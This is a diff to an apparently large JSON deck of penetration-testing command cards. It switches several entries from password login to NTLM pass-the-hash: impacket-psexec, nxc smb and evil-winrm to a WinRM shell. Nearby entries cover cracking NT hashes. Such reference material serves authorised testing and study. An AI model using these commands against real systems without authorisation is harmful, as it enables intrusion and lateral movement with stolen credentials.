@@ -29144,7 +29144,7 @@
     "explanation": "Crack an NT hash. Check first whether you can simply authenticate with it instead of cracking it"
    },
    {
-    "cmd": "impacket-psexec domain.local/user:password@$IP",
+    "cmd": "impacket-psexec -hashes :'<NTHASH>' '<DOMAIN>'/'<USER>'@$IP",
     "explanation": "Authenticate with the hash instead of cracking it - the biggest time saving on this card, and only NTLM works this way"
    }
   ],
@@ -29191,11 +29191,11 @@
     "explanation": "The same NT hash cracked with john rather than hashcat - an equivalent, not an extra step"
    },
    {
-    "cmd": "nxc smb $IP -u user -p 'password'",
+    "cmd": "nxc smb $IP -u '<USER>' -H '<NTHASH>'",
     "explanation": "Authenticate with a hash over SMB. Only NTLM can be used this way"
    },
    {
-    "cmd": "evil-winrm -i $IP -u 'user' -p 'password'",
+    "cmd": "evil-winrm -i $IP -u '<USER>' -H '<NTHASH>'",
     "explanation": "Authenticate with a hash to a WinRM shell on 5985"
    },
    {
